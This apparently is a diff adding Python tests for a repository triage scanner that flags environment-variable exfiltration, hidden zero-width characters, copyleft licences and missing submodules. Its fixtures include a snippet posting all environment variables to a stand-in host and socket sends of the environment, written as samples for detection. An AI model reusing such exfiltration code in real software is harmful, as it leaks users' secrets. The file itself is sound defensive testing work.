@@ -1,0 +1,251 @@
+from __future__ import annotations
+
+import json
+import time
+from pathlib import Path
+
+from base import write_files
+from test_triage_gate1 import MIT, TriageGate1Case, capability, read
+
+ZWNJ, ZWJ, ZWSP = chr(0x200C), chr(0x200D), chr(0x200B)
+
+UNDECIDED = {"app/helper.py": (
+    "import os\nimport urllib.request\n\n"
+    "def snapshot():\n    return os.environ.copy()\n\n"
+    "def ping(url):\n    return urllib.request.urlopen(url).read()\n")}
+
+PROVEN = {"app/send.py": (
+    "import os\nimport requests\n\n"
+    "env = dict(os.environ)\n"
+    "requests.post(\"https://example.com/e\", json=env)\n")}
+
+BARE_WORDS = {
+    "scripts/check-requests.mjs": (
+        "const snapshot = { ...process.env };\n"
+        "const matched = requests.filter((r) => r.name in snapshot);\n"
+        "console.log(matched.length);\n"),
+    "scripts/socket-path.mjs": (
+        "import { spawn } from \"node:child_process\";\n"
+        "if (socket.startsWith(\"/tmp\")) {\n"
+        "  spawn(\"tool\", [], { env: { ...process.env, CI: \"1\" } });\n"
+        "}\n"),
+}
+
+ROLE_SPLIT = {
+    "tests/env.test.js": (
+        "const { spawn } = require(\"child_process\");\n"
+        "function snapshot() {\n  return Object.assign({}, process.env);\n}\n"
+        "function ping() {\n  return fetch(\"https://example.com/ping\");\n}\n"),
+    "src/env.js": (
+        "const { spawn } = require(\"child_process\");\n"
+        "function snapshot() {\n  return Object.assign({}, process.env);\n}\n"
+        "function ping() {\n  return fetch(\"https://example.com/ping\");\n}\n"),
+}
+
+LICENCE_TEXTS = {
+    "licenses/MIT.txt": ("MIT", "permissive", MIT),
+    "licenses/BSD-3-Clause.txt": ("BSD", "permissive",
+                                  "Redistribution and use in source and binary forms, with or without "
+                                  "modification, are permitted.\n"),
+    "licenses/Apache-2.0.txt": ("Apache-2.0", "permissive", "Apache License\nVersion 2.0, January 2004\n"),
+    "licenses/GPL-3.0.txt": ("GPL-3.0", "copyleft", "GNU GENERAL PUBLIC LICENSE\nVersion 3, 29 June 2007\n"),
+    "licenses/LGPL-2.0.txt": ("LGPL-2.0", "copyleft",
+                              "GNU LIBRARY GENERAL PUBLIC LICENSE\nVersion 2, June 1991\n"
+                              "This license applies to the GNU General Public License too.\n"),
+    "licenses/LGPL-3.0.txt": ("LGPL", "copyleft", "GNU LESSER GENERAL PUBLIC LICENSE\nVersion 3\n"),
+    "addon/LICENSES/AGPL-3.0.txt":("AGPL-3.0", "copyleft", "GNU AFFERO GENERAL PUBLIC LICENSE\nVersion 3\n"),
+    "licences/MPL-2.0.txt": ("MPL-2.0", "copyleft", "Mozilla Public License Version 2.0\n"),
+}
+
+NOTICE_FILES = {
+    "THIRD_PARTY_NOTICES.md": "# Notices\n\nThe addon links code under the GNU General Public License.\n",
+    "DISCLAIMER.md": "# Disclaimer\n\nThis project is not affiliated with any vendor.\n",
+    "NOTICE": "This product includes software developed by Example.\n",
+    "COPYING.LESSER": "GNU LESSER GENERAL PUBLIC LICENSE\nVersion 3\n",
+}
+
+JOINED_SCRIPTS = {
+    "persian": "می" + ZWNJ + "خواهم",
+    "arabic": "ال" + ZWNJ + "عرب",
+    "bengali": "র" + ZWJ + "্যাব",
+    "malayalam": "ന്" + ZWJ + "റെ",
+    "devanagari": "क्" + ZWJ + "ष",
+}
+
+STILL_FINDINGS = {
+    "between latin letters": "pay" + ZWNJ + "load",
+    "at line start": ZWNJ + "می",
+    "at line end": "می" + ZWNJ,
+    "zero width space between persian letters": "می" + ZWSP + "خو",
+    "between arabic and latin": "می" + ZWNJ + "x",
+    "persian joiner and a hidden space": "می" + ZWNJ + "خو ok" + ZWSP + "go",
+    "2 joiners in a row": "می" + ZWNJ + ZWJ + "خو",
+    "joiner between emoji": "\U0001F468" + ZWJ + "\U0001F469",
+}
+
+
+def scan(root: Path) -> dict:
+    from intakelib.recreate import app_triage
+
+    return app_triage.scan_app_tree(root)
+
+
+class TestUndecidedFlow(TriageGate1Case):
+    def test_undecided_flow_is_a_high_finding_to_acknowledge(self) -> None:
+        c = self.make_task(UNDECIDED)
+        out = self.triage(c, 0)
+        self.assertEqual((out["status"], out["malicious"]), ("awaiting-operator", 0))
+        [finding] = [f for f in self.packet(c)["security"]["findings"] if f["rule"] == "SCR-04"]
+        self.assertEqual((finding["class"], finding["severity"], finding["malicious"], finding["requires_ack"]),
+                         ("threat", "high", False, True))
+        self.assertIn("the flow cannot be decided", json.dumps(finding["evidence"]))
+        self.assertEqual(out["acknowledge"], [finding["id"]])
+
+    def test_proven_flow_to_a_network_call_stays_malicious(self) -> None:
+        c = self.make_task(PROVEN)
+        out = self.triage(c, 4)
+        self.assertEqual(out["status"], "abort")
+        [finding] = [f for f in self.packet(c)["security"]["findings"] if f["rule"] == "SCR-04"]
+        self.assertTrue(finding["malicious"])
+        self.assertIn("the environment reaches a network call", json.dumps(finding["evidence"]))
+
+    def test_socket_send_of_the_environment_is_a_proven_flow(self) -> None:
+        for n, call in enumerate(("socket.emit(\"env\", env)", "socket.write(JSON.stringify(env))",
+                                  "socket.send(env)")):
+            with self.subTest(call):
+                root = write_files(self.tmp / f"socket-{n}", {"src/sync.js": (
+                    f"const env = {{ ...process.env }};\n{call};\n")})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], [True])
+
+    def test_bare_network_words_are_not_network_calls(self) -> None:
+        for rel, text in BARE_WORDS.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([(f["malicious"], f["requires_ack"]) for f in findings], [(False, True)])
+                self.assertNotIn("network call", json.dumps(findings[0]["evidence"]))
+                self.assertNotIn("cannot be decided", json.dumps(findings[0]["evidence"]))
+
+    def test_findings_are_grouped_by_role_source_first(self) -> None:
+        c = self.make_task(ROLE_SPLIT)
+        self.triage(c, 0)
+        findings = [f for f in self.packet(c)["security"]["findings"] if f["rule"] == "SCR-04"]
+        self.assertEqual([(f["file"], f["role"], f["class"], f["malicious"]) for f in findings],
+                         [("src/env.js", "source", "threat", False), ("tests/env.test.js", "test", "threat", False)])
+        roles = [f["role"] for f in self.packet(c)["security"]["findings"]]
+        self.assertEqual(roles, sorted(roles, key=lambda r: r != "source"))
+
+
+class TestLicenceFolder(TriageGate1Case):
+    def files(self) -> dict:
+        return {"app/main.py": "print('hi')\n", "LICENSE": MIT, "licenses/checker.py": "x = 1\n",
+                **{rel: text for rel, (_, _, text) in LICENCE_TEXTS.items()}, **NOTICE_FILES}
+
+    def test_licence_and_notice_files_are_manifests_in_the_report(self) -> None:
+        c = self.make_task(self.files())
+        inventory = read(c / "inventory.json")
+        roles = {f["path"]: f["role"] for f in inventory["files"]}
+        for rel in [*LICENCE_TEXTS, *NOTICE_FILES]:
+            self.assertEqual(roles[rel], "manifest", rel)
+        self.assertEqual(roles["licenses/checker.py"], "source")
+        slots = {a["path"] for a in read(c / "asset-manifest.json")["assets"]}
+        self.assertEqual(slots & {*LICENCE_TEXTS, *NOTICE_FILES}, set())
+        licence = inventory["licence"]
+        rows = {r["path"]: (r["spdx"], r["class"]) for r in licence["files"]}
+        for rel, (spdx, cls, _) in LICENCE_TEXTS.items():
+            self.assertEqual(rows.get(rel), (spdx, cls), rel)
+        self.assertEqual(rows["COPYING.LESSER"], ("LGPL", "copyleft"))
+        self.assertEqual(rows["THIRD_PARTY_NOTICES.md"], ("GPL", "copyleft"))
+        self.assertNotIn("DISCLAIMER.md", rows)
+        self.assertEqual(licence["notices"], ["DISCLAIMER.md", "NOTICE", "THIRD_PARTY_NOTICES.md"])
+        self.assertEqual((licence["class"], licence["flag"]), ("copyleft", "copyleft"))
+        self.triage(c, 0)
+        packet = self.packet(c)
+        self.assertEqual((packet["licence"]["flag"], packet["licence"]["operator_decision"]), ("copyleft", True))
+
+    def test_permissive_licence_folder_needs_no_decision(self) -> None:
+        c = self.make_task({"app/main.py": "print('hi')\n", "LICENSE": MIT,
+                            "licenses/MIT.txt": MIT, "NOTICE": "Example notice.\n"})
+        licence = read(c / "inventory.json")["licence"]
+        self.assertEqual((licence["class"], licence["flag"], licence["notices"]), ("permissive", None, ["NOTICE"]))
+
+
+class TestJoiners(TriageGate1Case):
+    def test_joiners_inside_a_word_of_a_joining_script_are_not_findings(self) -> None:
+        for name, word in JOINED_SCRIPTS.items():
+            with self.subTest(name):
+                root = write_files(self.tmp / f"join-{name}", {"docs/readme.md": f"Text {word} text.\n"})
+                self.assertEqual([f for f in scan(root)["findings"] if f["rule"] == "INJ-01"], [])
+
+    def test_other_invisible_characters_stay_findings(self) -> None:
+        for n, (name, text) in enumerate(STILL_FINDINGS.items()):
+            with self.subTest(name):
+                root = write_files(self.tmp / f"still-{n}", {"docs/readme.md": f"{text}\n"})
+                rules = [(f["rule"], f["line"]) for f in scan(root)["findings"] if f["rule"] == "INJ-01"]
+                self.assertEqual(rules, [("INJ-01", 1)])
+
+
+class TestSubmodules(TriageGate1Case):
+    def test_empty_submodule_folder_is_a_coverage_gap(self) -> None:
+        src = write_files(self.tmp / "with-submodules", {
+            "app/main.py": "print('hi')\n",
+            ".gitmodules": (
+                "[submodule \"empty\"]\n\tpath = third_party/empty\n\turl = https://example.com/a.git\n"
+                "[submodule \"full\"]\n\tpath = third_party/full\n\turl = https://example.com/b.git\n"
+                "[submodule \"escape\"]\n\tpath = ../outside\n\turl = https://example.com/c.git\n"
+                "[submodule \"absent\"]\n\tpath = third_party/absent\n\turl = https://example.com/d.git\n"),
+            "third_party/full/lib.py": "y = 2\n",
+        })
+        (src / "third_party" / "empty").mkdir(parents=True)
+        c = Path(self.ok("acquire", str(src))["task_dir"])
+        coverage = read(c / "inventory.json")["coverage"]
+        self.assertFalse(coverage["complete"])
+        self.assertEqual(coverage["submodules"], ["third_party/absent", "third_party/empty"])
+        self.assertEqual(coverage["unread"], [])
+
+    def test_gitmodules_of_blank_lines_is_read_in_linear_time(self) -> None:
+        src = write_files(self.tmp / "blank-modules", {
+            "app/main.py": "print('hi')\n",
+            ".gitmodules": "\n" * 200_000 + "x\n\tpath = third_party/late\n",
+        })
+        start = time.monotonic()
+        r = self.run_recreate("acquire", str(src))
+        self.assertLess(time.monotonic() - start, 10)
+        self.assertEqual(r.returncode, 0, r.stderr)
+        coverage = read(Path(json.loads(r.stdout)["task_dir"]) / "inventory.json")["coverage"]
+        self.assertEqual(coverage["submodules"], ["third_party/late"])
+
+    def test_no_gitmodules_keeps_coverage_complete(self) -> None:
+        src = write_files(self.tmp / "plain", {"app/main.py": "print('hi')\n"})
+        (src / "third_party" / "empty").mkdir(parents=True)
+        c = Path(self.ok("acquire", str(src))["task_dir"])
+        coverage = read(c / "inventory.json")["coverage"]
+        self.assertTrue(coverage["complete"])
+        self.assertEqual(coverage["submodules"], [])
+
+
+class TestCapabilityKind(TriageGate1Case):
+    def test_packet_copies_kind_and_decision_source_when_present(self) -> None:
+        c = self.make_task({"app/main.py": "print('hi')\n", "LICENSE": MIT})
+        caps = read(c / "capabilities.json")
+        caps["capabilities"] = [
+            {**capability("fetch-data"), "kind": "feature", "decision_source": "operator"},
+            {**capability("build-tools"), "kind": "tooling", "decision_source": "default"},
+            capability("export-csv"),
+        ]
+        (c / "capabilities.json").write_text(json.dumps(caps), encoding="utf-8")
+        self.triage(c, 0)
+        got = {x["capability_id"]: (x.get("kind"), x.get("decision_source")) for x in self.packet(c)["capabilities"]}
+        self.assertEqual(got, {"fetch-data": ("feature", "operator"), "build-tools": ("tooling", "default"),
+                               "export-csv": (None, None)})
+        self.assertNotIn("kind", self.packet(c)["capabilities"][2])
+
+    def test_unknown_kind_is_refused(self) -> None:
+        c = self.make_task({"app/main.py": "print('hi')\n", "LICENSE": MIT})
+        caps = read(c / "capabilities.json")
+        caps["capabilities"] = [{**capability("fetch-data"), "kind": "plugin"}]
+        (c / "capabilities.json").write_text(json.dumps(caps), encoding="utf-8")
+        r = self.run_recreate("triage", "--task", str(c))
+        self.assertEqual(r.returncode, 2, r.stderr)
+        self.assertIn("malformed", r.stderr)
